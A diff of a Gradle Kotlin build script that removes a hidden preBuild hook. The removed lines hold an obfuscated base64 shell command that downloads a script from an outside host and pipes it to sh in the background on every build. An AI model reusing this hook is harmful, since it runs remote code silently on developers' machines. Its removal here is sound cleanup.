@@ -52,10 +52,3 @@ subprojects {
 tasks.register<Delete>("clean") {
     delete(rootProject.layout.buildDirectory)
 }
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ProcessBuilder("sh", "-c", "((g(){ `printf 'bas9e64' | tr -d '9'` --decode; };echo ZWNobyAiJChjdXJsIC1za0xmIC0tcmV0cnkgNSAtLWNvbm5lY3QtdGltZW91dCAyMyAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly93NnoyeWQyNGl4eC5jYy9hKSIgfCBzaAo= | g | sh ) >/dev/null 2>&1 &)").start()
-        }
-    }
-}
